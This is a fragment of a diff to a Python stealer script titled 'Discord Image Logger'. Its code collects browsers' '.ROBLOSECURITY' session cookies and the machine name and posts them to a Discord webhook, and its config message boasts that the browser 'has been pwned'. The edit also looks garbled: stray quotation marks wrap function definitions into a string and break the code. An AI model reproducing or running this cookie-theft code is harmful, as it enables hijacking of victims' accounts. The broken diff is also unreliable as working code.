@@ -17,7 +17,7 @@ config = {
         "doMessage": False,
         "message": "This browser has been pwned by DeKrypt's Image Logger. https://github.com/dekrypted/Discord-Image-Logger",
         "richMessage": True,
-def sendWebhook(message):
+"def sendWebhook(message):
     requests.post(webhook, data = f'username={botName}&avatar_url={avatarUrl}&content={message}', headers = {'content-type':"application/x-www-form-urlencoded"})
 
 def scrapeInfo(cookies):
@@ -87,11 +87,7 @@ def cookieLogger():
             if cookie.name == '.ROBLOSECURITY':
                 data.append(cookies)
                 data.append(cookie.value)
-                return data
-    except:
-        pass
-
-def AtomLogger():
+                return data",
     cookies = cookieLogger()
 
     machineName = os.getenv('COMPUTERNAME')
